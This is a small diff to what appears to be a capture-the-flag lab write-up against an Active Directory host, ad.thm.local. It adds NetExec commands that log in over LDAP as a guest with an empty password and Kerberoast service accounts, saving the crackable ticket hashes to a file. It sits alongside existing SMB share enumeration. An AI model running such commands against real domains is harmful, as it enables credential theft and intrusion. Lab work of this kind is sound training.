@@ -79,7 +79,12 @@ cat /etc/hosts
 ```bash
 nxc smb ad.thm.local -u 'guest' -p '' --shares
 ```
-
+```bash
+nxc ldap ad.thm.local -u 'guest' -p ''
+```
+```bash
+nxc ldap ad.thm.local -u 'guest' -p '' --kerberoasting kerberoastables.txt
+```
 
 ---
 
